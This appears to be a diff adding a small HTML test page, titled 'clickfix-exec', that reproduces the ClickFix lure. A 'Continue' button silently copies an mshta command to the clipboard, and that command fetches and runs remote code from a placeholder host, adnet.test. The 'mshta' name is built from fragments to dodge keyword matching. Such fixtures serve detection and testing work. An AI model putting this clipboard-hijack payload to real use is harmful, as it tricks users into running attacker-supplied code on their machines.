@@ -1,0 +1,8 @@
+<!doctype html><meta charset="utf-8"><title>clickfix-exec</title>
+<style>body{font:16px system-ui;margin:0;padding:20px;background:#111;color:#eee} #go{position:absolute;left:40px;top:80px;width:200px;height:60px;font-size:20px}</style>
+<h1>clickfix-exec</h1>
+<button id=go>Continue</button><textarea id=t style='position:absolute;left:-9999px'></textarea>
+<script>
+const t = document.getElementById('t');
+t.value = ['ms', 'hta'].join('') + ' http://adnet.test:8777/verify';
+document.getElementById('go').onclick = () => { t.select(); window.result = document.execCommand('copy'); };</script>
